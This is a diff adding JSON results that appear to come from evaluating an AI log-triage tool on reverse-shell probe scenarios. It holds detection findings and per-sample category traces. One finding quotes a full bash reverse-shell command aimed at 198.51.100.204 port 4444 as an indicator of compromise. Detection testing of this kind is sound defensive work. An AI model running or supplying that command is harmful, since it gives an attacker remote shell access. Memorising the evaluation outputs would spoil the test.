+      "findings_supported": 1,
+      "rules_fired": [
+        "triage:commands"
+      ],
+      "parse_ok": true,
+      "invalid_refs": 0,
+      "valid_refs": 6,
+      "ips_not_in_logs": 0,
+      "unknown_techniques": 0,
+      "tool_calls": 0,
+      "tool_errors": 0,
+      "model_calls": 3,
+      "invalid_items": 0,
+      "wall_seconds": 30.7,
+      "prompt_tokens": 1607,
+      "generated_tokens": 79,
+      "prompt_version": "t2",
+      "contradictions": 0,
+      "overview": true,
+      "enrich": true,
+      "strip_comments": true,
+      "duplicate_calls": 0,
+      "backend_retries": 0,
+      "mode": "triage",
+      "report": {
+        "verdict": "malicious",
+        "threshold": "medium",
+        "findings": [
+          {
+            "rule_id": "triage:commands",
+            "severity": "high",
+            "title": "Commands run with sudo or by cron",
+            "summary": "running a reverse shell command which is unauthorized and suspicious",
+            "evidence": [
+              "syslog:15",
+              "syslog:16",
+              "syslog:18",
+              "syslog:19",
+              "syslog:21",
+              "syslog:22"
+            ],
+            "techniques": [],
+            "iocs": {
+              "ips": [
+                "198.51.100.204"
+              ],
+              "users": [
+                "opsadmin"
+              ],
+              "commands": [
+                "/bin/bash -c 'bash -i >& /dev/tcp/198.51.100.204/4444 0>&1'"
+              ]
+            }
+          }
+        ]
+      },
+      "quoted_injection": false,
+      "injection": false
+    }
+  ],
+  "traces": {
+    "probeb_reverse_shell-s0": [
+      {
+        "category": "logins",
+        "items": 8,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s1": [
+      {
+        "category": "logins",
+        "items": 9,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 3,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s10": [
+      {
+        "category": "logins",
+        "items": 8,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 1,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s11": [
+      {
+        "category": "logins",
+        "items": 6,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s12": [
+      {
+        "category": "logins",
+        "items": 7,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 3,
+        "verdict": "suspicious",
+        "flagged": [
+          2
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s13": [
+      {
+        "category": "logins",
+        "items": 7,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 3,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s14": [
+      {
+        "category": "logins",
+        "items": 5,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s15": [
+      {
+        "category": "logins",
+        "items": 8,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 3,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "web",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s2": [
+      {
+        "category": "logins",
+        "items": 5,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s3": [
+      {
+        "category": "logins",
+        "items": 9,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s4": [
+      {
+        "category": "logins",
+        "items": 7,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          2
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s5": [
+      {
+        "category": "logins",
+        "items": 6,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 1,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s6": [
+      {
+        "category": "logins",
+        "items": 7,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s7": [
+      {
+        "category": "logins",
+        "items": 6,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 1,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s8": [
+      {
+        "category": "logins",
+        "items": 5,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 1,
+        "verdict": "suspicious",
+        "flagged": [
+          1
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ],
+    "probeb_reverse_shell-s9": [
+      {
+        "category": "logins",
+        "items": 6,
+        "verdict": "routine",
+        "flagged": []
+      },
+      {
+        "category": "commands",
+        "items": 2,
+        "verdict": "suspicious",
+        "flagged": [
+          2
+        ]
+      },
+      {
+        "category": "accounts",
+        "items": 1,
+        "verdict": "routine",
+        "flagged": []
+      }
+    ]
+  }
+}
